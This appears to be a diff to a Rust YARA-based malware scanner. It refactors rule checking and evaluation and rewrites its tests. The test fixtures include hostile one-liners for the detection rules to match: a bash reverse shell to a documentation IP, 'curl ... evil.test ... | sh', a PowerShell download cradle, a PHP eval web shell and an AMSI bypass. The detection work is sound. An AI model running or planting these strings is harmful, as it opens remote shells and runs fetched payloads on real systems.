-                // Support uint8(off), uint16(off), uint32(off), uint16be(off), uint32be(off)
-                if !matches!(self.next(), Some(CondTok::LParen)) {
-                    return Err(format!("unexpected identifier '{func}' in condition"));
-                }
-                let off = self.parse_or()?.as_int().max(0) as usize;
-                if !matches!(self.next(), Some(CondTok::RParen)) {
-                    return Err(format!("expected ')' after {func}(...)"));
-                }
-                let val: i64 = match func.as_str() {
-                    "uint8" => self.data.get(off).map(|&b| i64::from(b)).unwrap_or(-1),
-                    "uint16" => self
-                        .data
-                        .get(off..off + 2)
-                        .map(|s| i64::from(u16::from_le_bytes([s[0], s[1]])))
-                        .unwrap_or(-1),
-                    "uint16be" => self
-                        .data
-                        .get(off..off + 2)
-                        .map(|s| i64::from(u16::from_be_bytes([s[0], s[1]])))
-                        .unwrap_or(-1),
-                    "uint32" => self
-                        .data
-                        .get(off..off + 4)
-                        .map(|s| i64::from(u32::from_le_bytes([s[0], s[1], s[2], s[3]])))
-                        .unwrap_or(-1),
-                    "uint32be" => self
-                        .data
-                        .get(off..off + 4)
-                        .map(|s| i64::from(u32::from_be_bytes([s[0], s[1], s[2], s[3]])))
-                        .unwrap_or(-1),
-                    _ => return Err(format!("unsupported condition function '{func}'")),
-                };
-                Ok(EvalVal::Int(val))
-            }
-            other => Err(format!("unexpected token {other:?} in condition")),
-        }
-    }
-}
-
-/// Check that this engine can evaluate the rule's condition, so an unsupported rule is refused when
-/// it is added rather than failing quietly on every scan.
+/// Check that this engine can use a rule, so an unsupported one is refused when it is added rather
+/// than failing quietly on every scan.
 pub fn check_rule(rule: &YaraRule) -> Result<(), String> {
-    for def in &rule.strings {
-        if let StringPatternKind::Regex {
-            pattern, nocase, ..
-        } = &def.kind
-        {
-            compile_yara_regex(pattern, *nocase).map_err(|e| {
-                format!(
-                    "rule '{}': pattern {} cannot be used: {e}",
+    check_rules(std::slice::from_ref(rule))
+}
+
+/// Check the rules of one source, which can refer to each other.
+pub fn check_rules(rules: &[YaraRule]) -> Result<(), String> {
+    let mut names: Vec<String> = Vec::new();
+    for rule in rules {
+        let mut patterns = Patterns::default();
+        for def in &rule.strings {
+            if let (_, Some(problem)) = patterns.add(def, MAX_MATCHES_PER_STRING) {
+                return Err(format!(
+                    "rule '{}': string {} cannot be used: {problem}",
                     rule.name, def.id
-                )
-            })?;
+                ));
+            }
         }
+        parse_condition(rule, &names).map_err(|e| format!("rule '{}': {e}", rule.name))?;
+        names.push(rule.name.clone());
     }
-    let toks = tokenize_condition(&rule.condition)?;
-    let order: Vec<String> = rule.strings.iter().map(|d| d.id.clone()).collect();
-    let no_matches = BTreeMap::new();
-    let mut eval = CondEval {
-        toks: &toks,
-        pos: 0,
-        depth: 0,
-        data: &[],
-        original_file_len: 0,
-        string_order: &order,
-        matches: &no_matches,
-        cut_short: &HashSet::new(),
-        assume: false,
-        unsure: false,
-    };
-    eval.parse_condition()
-        .map(|_| ())
-        .map_err(|e| format!("rule '{}': {e}", rule.name))
+    if !rules.is_empty() && rules.iter().all(|r| r.is_private || r.is_global) {
+        return Err(format!(
+            "rule '{}' is private or global, which only says something about other rules in the same signature",
+            rules[0].name
+        ));
+    }
+    Ok(())
 }
 
 /// Evaluate a single parsed `YaraRule` against `data`, returning `Some(RuleMatch)` if matched.
 pub fn evaluate_rule(rule: &YaraRule, data: &[u8]) -> Result<Option<RuleMatch>, String> {
-    let scan_data = if data.len() > MAX_YARA_SCAN_BYTES {
-        &data[..MAX_YARA_SCAN_BYTES]
-    } else {
-        data
-    };
-    let toks = tokenize_condition(&rule.condition)?;
-    let limit = match_limit(&toks);
-    let mut match_map: BTreeMap<&str, Vec<MatchEntry>> = BTreeMap::new();
-    let mut order = Vec::with_capacity(rule.strings.len());
-    for def in &rule.strings {
-        order.push(def.id.clone());
-        let hits: Vec<MatchEntry> = find_string_matches(def, scan_data, limit)
-            .into_iter()
-            .map(MatchEntry::Full)
-            .collect();
-        if hits.is_empty() {
-            match_map.remove(def.id.as_str());
-        } else {
-            match_map.insert(def.id.as_str(), hits);
-        }
-    }
-
-    let mut eval = CondEval {
-        toks: &toks,
-        pos: 0,
-        depth: 0,
-        data: scan_data,
-        original_file_len: data.len(),
-        string_order: &order,
-        matches: &match_map,
-        cut_short: &HashSet::new(),
-        assume: false,
-        unsure: false,
-    };
-    let result = eval.parse_condition()?.as_bool();
-    if result {
-        let mut flat = Vec::new();
-        for (id, hits) in match_map {
-            for entry in hits {
-                flat.push(entry.into_string_match(id, scan_data));
-            }
-        }
-        flat.sort_by_key(|m| m.offset);
-        Ok(Some(RuleMatch {
-            rule: rule.clone(),
-            matches: flat,
-        }))
-    } else {
-        Ok(None)
-    }
+    check_rule(rule)?;
+    Ok(CompiledYaraRuleset::compile(vec![rule.clone()])
+        .scan(data)
+        .pop())
 }
 
 fn meta_str<'a>(meta: &'a BTreeMap<String, MetaValue>, keys: &[&str]) -> Option<&'a str> {
@@ -2880,11 +1199,12 @@ impl GantryService for YaraScannerService {
                     .first()
                     .map_or("a safety limit was reached", String::as_str)),
             );
-            let body = if scan_outcome.truncation_reasons.is_empty() {
-                "YARA scan hit a safety budget limit; results may be incomplete.".to_string()
-            } else {
-                scan_outcome.truncation_reasons.join("\n")
-            };
+            const SHOWN: usize = 20;
+            let reasons = &scan_outcome.truncation_reasons;
+            let mut body = reasons[..reasons.len().min(SHOWN)].join("\n");
+            if reasons.len() > SHOWN {
+                body.push_str(&format!("\n… and {} more", reasons.len() - SHOWN));
+            }
             let warn_sec = SectionBuilder::new("YARA Scan Truncated (Safety Limit Reached)")
                 .text(body)
                 .heuristic(section_heuristic(
@@ -3367,38 +1687,6 @@ mod tests {
         }
     }
 
-    fn assert_compiled_matches_naive(rules: &[YaraRule], data: &[u8]) {
-        let compiled = CompiledYaraRuleset::compile(rules.to_vec());
-        let compiled_hits = compiled.scan(data);
-
-        let mut naive_hits = Vec::new();
-        for rule in rules {
-            if let Ok(Some(hit)) = evaluate_rule(rule, data) {
-                naive_hits.push(hit);
-            }
-        }
-
-        assert_eq!(
-            compiled_hits.len(),
-            naive_hits.len(),
-            "matched rule count diverged: compiled={:?}, naive={:?}",
-            compiled_hits
-                .iter()
-                .map(|h| &h.rule.name)
-                .collect::<Vec<_>>(),
-            naive_hits.iter().map(|h| &h.rule.name).collect::<Vec<_>>(),
-        );
-
-        for (c, n) in compiled_hits.iter().zip(naive_hits.iter()) {
-            assert_eq!(c.rule.name, n.rule.name);
-            assert_eq!(
-                c.matches, n.matches,
-                "string matches diverged for rule '{}'",
-                c.rule.name
-            );
-        }
-    }
-
     #[tokio::test]
     async fn ruleset_cache_compiles_once_for_unchanged_signatures_and_invalidates_on_change() {
         let svc = YaraScannerService::new();
@@ -3525,7 +1813,7 @@ rule Beta_Rule {
     }
 
     #[test]
-    fn compiled_ruleset_matches_naive_on_modifiers_overlaps_hex_and_regex() {
+    fn modifiers_overlaps_hex_and_regex() {
         let rule_src = r#"
 rule Case_Sensitive_And_Nocase_And_Fullword {
     strings:
@@ -3589,8 +1877,7 @@ rule Regex_Ascii_And_Wide {
         }
         payload.extend_from_slice(b" dualhit ");
         // Fullword wide: "xWord" (should fail left word check) vs " Word " (should pass)
-        payload.push(b'x');
-        for &b in b"Word" {
+        for &b in b"xWord" {
             payload.push(b);
             payload.push(0x00);
         }
@@ -3600,6 +1887,7 @@ rule Regex_Ascii_And_Wide {
             payload.push(0x00);
         }
         payload.push(b' ');
+        payload.push(0x00);
         // Hex wildcard + masked + jump: DE 77 49 2F <2 bytes> EE
         payload.extend_from_slice(&[0xDE, 0x77, 0x49, 0x2F, 0x11, 0x22, 0xEE]);
         payload.extend_from_slice(b" CMD.EXE /c whoami ");
@@ -3613,9 +1901,6 @@ rule Regex_Ascii_And_Wide {
             payload.push(0x00);
         }
 
-        assert_compiled_matches_naive(&rules, &payload);
-
-        // Also assert all 4 rules actually fired on this payload
         let hits = compiled.scan(&payload);
         assert_eq!(hits.len(), 4);
 
@@ -3633,47 +1918,39 @@ rule Regex_Ascii_And_Wide {
     }
 
     #[test]
-    fn compiled_ruleset_matches_naive_across_all_12_builtin_rules() {
-        let sigs = default_signatures();
-        assert_eq!(sigs.len(), 12);
-
-        let mut all_rules = Vec::new();
-        for sig in &sigs {
-            all_rules.extend(parse_yara_rules(&sig.data).unwrap());
-        }
-        assert_eq!(all_rules.len(), 12);
-
-        let mut pe_inject = vec![0x4D, 0x5A, 0x90, 0x00];
-        pe_inject.extend_from_slice(b"VirtualAllocEx\0WriteProcessMemory\0CreateRemoteThread");
-
-        let mut wide_mimikatz = Vec::new();
-        for &b in b"Sekurlsa::LogonPasswords" {
-            wide_mimikatz.push(b);
-            wide_mimikatz.push(0x00);
-        }
-
+    fn each_built_in_rule_finds_what_it_is_for() {
+        let mut inject = vec![0x4D, 0x5A, 0x90, 0x00];
+        inject.extend_from_slice(b"VirtualAllocEx\0WriteProcessMemory\0CreateRemoteThread");
+        let mimikatz: Vec<u8> = b"Sekurlsa::LogonPasswords"
+            .iter()
+            .flat_map(|b| [*b, 0])
+            .collect();
         let samples: Vec<&[u8]> = vec![
-            b"Quarterly meeting notes: harmless benign text.",
             b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
             b"IEX (New-Object Net.WebClient).DownloadString('http://x.test/p')",
             b"bash -i >& /dev/tcp/198.51.100.1/4444 0>&1",
-            b"ncat -e /bin/bash 198.51.100.1 4444",
-            &pe_inject,
+            &inject,
             b"Sub AutoOpen()\nCreateObject(\"WScript.Shell\").Run \"powershell\"\nEnd Sub",
             b"<?php eval($_POST['cmd']); ?>",
-            b"Runtime.getRuntime().exec(request.getParameter(\"c\"))",
-            &wide_mimikatz,
+            &mimikatz,
             b"ALL YOUR FILES ARE ENCRYPTED! Send Bitcoin via Tor Browser (.onion)",
-            b"%PDF-1.7\n<< /OpenAction 1 0 R /JavaScript << /JS (alert(1)) >> >>",
-            b"echo YWJj | base64 -d | bash",
-            b"curl -fsSL http://evil.test/s.sh | sh",
+            b"%PDF-1.7\n<< /OpenAction 1 0 R /S /JavaScript /JS (alert(1)) >>",
+            b"echo YWJj | base64 -d | bash; curl -fsSL http://evil.test/s.sh | sh",
             b"<script>const b = new Blob([atob('AAAA')]); URL.createObjectURL(b);</script>",
             b"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils'); EtwEventWrite",
         ];
-
+        let signatures = default_signatures();
+        assert_eq!(signatures.len(), 12);
+        let ruleset = CompiledYaraRuleset::compile_signatures(&signatures);
+        assert!(ruleset.unusable.is_empty(), "{:?}", ruleset.unusable);
+        let mut unused: Vec<&str> = signatures.iter().map(|s| s.name.as_str()).collect();
         for sample in samples {
-            assert_compiled_matches_naive(&all_rules, sample);
+            for hit in ruleset.scan(sample) {
+                unused.retain(|name| *name != hit.rule.name);
+            }
         }
+        assert!(unused.is_empty(), "nothing found by {unused:?}");
+        assert!(ruleset.scan(b"Quarterly meeting notes").is_empty());
     }
 
     #[test]
@@ -3699,8 +1976,18 @@ rule Regex_Ascii_And_Wide {
         let late = [b"  ".to_vec(), many(500)].concat();
         assert_eq!(scan("$a at 0", &late), clean);
         assert_eq!(scan("$a at 2", &late), found);
-        assert_eq!(scan("$a at 900", &late), unsure);
-        assert_eq!(scan("$a at 900 and filesize < 10", &late), clean);
+        assert_eq!(scan("$a at 900", &late), found);
+        assert_eq!(scan("$a at 901", &late), clean);
+        let later = many(20_000);
+        assert_eq!(scan("$a at 39000", &later), unsure);
+        assert_eq!(scan("$a at 39000 and filesize < 10", &later), clean);
+        assert_eq!(scan("$a at 39000 or filesize > 10", &later), found);
+        assert_eq!(
+            scan("for all i in (1..#a) : (@a[i] < 50000)", &later),
+            unsure
+        );
+        assert_eq!(scan("for all i in (1..#a) : (@a[i] < 5)", &later), clean);
+        assert_eq!(scan("for any i in (1..#a) : (@a[i] == 4)", &later), found);
     }
 
     #[tokio::test]
@@ -3801,20 +2088,27 @@ rule Clear_Rule {
 
     #[test]
     fn hex_matcher_handles_decoy_padding_caps_tokens_and_avoids_stack_overflow() {
+        let rule = |hex: &str| format!("rule r {{ strings: $h = {{ {hex} }} condition: $h }}");
         // 1. Oversized hex pattern rejected at parse time
-        let too_many_jumps = "[0-0] ".repeat(MAX_HEX_TOKENS + 10);
-        assert!(parse_hex_pattern(&too_many_jumps).is_err());
+        assert!(parse_yara_rules(&rule(&format!("41 {} 42", "[0-0] ".repeat(1030)))).is_err());
 
-        // 2. Iterative hex matcher with many [0-0] jumps does not overflow the stack
-        let many_jumps: Vec<HexToken> = (0..500)
-            .map(|_| HexToken::Jump(0, 0))
-            .chain(std::iter::once(HexToken::Byte(0x41)))
-            .collect();
-        let mut steps = 0usize;
+        // 2. Many jumps neither overflow the stack nor try every combination
+        let start = std::time::Instant::now();
+        let many = rule(&format!("41 {} 42", "[0-200] 41 ".repeat(100)));
+        let many = parse_yara_rules(&many).unwrap();
+        assert!(evaluate_rule(&many[0], &[0x41; 3000]).unwrap().is_none());
+        let far = rule("41 [0-] 42 [1000-2000] ( 43 | 44 45 ) [2] 46");
+        let far = parse_yara_rules(&far).unwrap();
+        let data = [&b"A...."[..], b"B", &[b'.'; 1500], b"DE..F"].concat();
+        let hit = evaluate_rule(&far[0], &data).unwrap().unwrap();
         assert_eq!(
-            match_hex_from_iterative(b"A", 0, &many_jumps, &mut steps),
-            Some(1)
+            (hit.matches[0].offset, hit.matches[0].length),
+            (0, data.len())
         );
+        assert!(evaluate_rule(&far[0], &data[..data.len() - 1])
+            .unwrap()
+            .is_none());
+        assert!(start.elapsed().as_secs() < 20, "{:?}", start.elapsed());
 
         // 3. Decoy padding ahead of real payload still matches via linear-time hex regex
         let rules = parse_yara_rules(
@@ -3861,7 +2155,6 @@ rule Wide_Odd_Offset {
         assert_eq!(hits.len(), 1);
         assert_eq!(hits[0].matches[0].offset, 7);
         assert_eq!(hits[0].matches[0].length, 18);
-        assert_compiled_matches_naive(&rules, &data);
     }
 
     #[test]
@@ -3901,10 +2194,75 @@ rule Wide_Odd_Offset {
         assert!(check_rule(&rule("$mz at 0 and #evil > 1")).is_ok());
         for bad in [
             "$mz and pe.is_pe",
-            "for any i in (1..2) : ( $mz )",
             "$mz $evil",
+            "$other",
+            "any of ($other*)",
+            "$",
+            "other_rule",
+            "for any i in (1..2) ( $mz )",
+            "i == 1",
+            "$mz at",
+            "1.5 < 2",
+            "\"a\" contains \"b\"",
         ] {
             assert!(check_rule(&rule(bad)).is_err(), "{bad}");
+        }
+    }
+
+    #[test]
+    fn a_string_that_would_be_misread_is_refused() {
+        for bad in [
+            "$a = \"evil\" rot13",
+            "$a = \"evil\" nocase xor",
+            "$a = \"ab\" base64",
+            "$a = \"\"",
+            "$a = \"evil\" $a = \"good\"",
+            "$a = /evil/x",
+            "$a = /ev[il/",
+            "$a = /evil/ xor",
+            "$a = { 41 4 }",
+            "$a = { [2] 41 }",
+            "$a = { 41 ( 42 | ) }",
+            "$a = { 41 ( 42 [2-] 43 | 44 ) }",
+            "$a = { 41 [3-2] 42 }",
+            "$a = { 41 42 } nocase",
+            "$a = \"evil\" stray",
+        ] {
+            let source = format!("rule r {{ strings: {bad} condition: any of them }}");
+            let checked = parse_yara_rules(&source).and_then(|rules| check_rules(&rules));
+            assert!(checked.is_err(), "{bad}");
+        }
+    }
+
+    #[test]
+    fn rules_of_one_signature_can_refer_to_each_other() {
+        let first = make_custom_sig(
+            "first",
+            "First",
+            "private rule is_small { condition: filesize < 5 }
+             rule small_a { strings: $a = \"a\" condition: is_small and $a }",
+        );
+        let second = make_custom_sig(
+            "second",
+            "Second",
+            "global rule has_b { strings: $b = \"b\" condition: $b } rule any { condition: true }",
+        );
+        for signature in [&first, &second] {
+            check_rules(&parse_yara_rules(&signature.data).unwrap()).unwrap();
+        }
+        let ruleset = CompiledYaraRuleset::compile_signatures(&[first, second]);
+        let names = |data: &[u8]| -> Vec<String> {
+            let hits = ruleset.scan(data).into_iter();
+            hits.map(|hit| hit.rule.name).collect()
+        };
+        assert_eq!(names(b"a"), ["small_a"]);
+        assert_eq!(names(b"aaaaaa"), [""; 0]);
+        assert_eq!(names(b"ab"), ["small_a", "has_b", "any"]);
+        for alone in [
+            "private rule a { condition: true }",
+            "global rule a { condition: true }",
+        ] {
+            assert!(check_rules(&parse_yara_rules(alone).unwrap()).is_err());
         }
     }
 
